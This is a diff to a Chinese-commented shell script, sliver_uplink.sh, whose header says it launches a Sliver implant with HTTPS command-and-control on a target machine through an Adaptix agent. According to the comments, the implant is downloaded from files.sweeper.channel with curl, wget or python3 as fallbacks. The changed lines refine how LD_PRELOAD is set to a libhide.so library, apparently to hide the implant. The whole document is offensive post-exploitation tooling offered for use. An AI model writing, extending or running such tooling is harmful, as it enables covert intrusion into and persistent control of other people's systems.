@@ -1,5 +1,5 @@
 #!/bin/sh
-# sliver_uplink.sh v1.4 - 经 Adaptix agent 在目标机拉起 Sliver 植入体（HTTPS C2）
+# sliver_uplink.sh v1.5 - 经 Adaptix agent 在目标机拉起 Sliver 植入体（HTTPS C2）
 # 用法: sh sliver_uplink.sh [--url URL] [--bin PATH] [--dry-run]
 # 默认从 files.sweeper.channel 下载 gzip 版植入体（快）；curl/wget/python3 兜底。
 set -u
@@ -24,6 +24,11 @@ fi
 if [ -z "$PRELOAD" ] && [ -f /usr/local/lib/libhide.so ]; then
     PRELOAD=/usr/local/lib/libhide.so
 fi
+_pl_ok=""
+for _pl_tok in $PRELOAD; do
+    [ -f "$_pl_tok" ] && _pl_ok="$_pl_ok $_pl_tok"
+done
+PRELOAD=${_pl_ok# }
 [ -n "$PRELOAD" ] && export LD_PRELOAD="$PRELOAD"
 
 
